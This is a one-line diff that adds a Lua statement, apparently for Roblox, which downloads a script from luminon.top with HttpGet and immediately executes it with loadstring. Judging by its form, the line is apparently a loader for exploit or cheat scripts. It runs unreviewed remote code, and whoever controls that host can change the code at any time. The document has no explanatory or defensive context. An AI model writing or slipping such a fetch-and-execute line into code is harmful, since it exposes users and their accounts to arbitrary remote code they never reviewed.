@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://luminon.top/loader.lua"))()
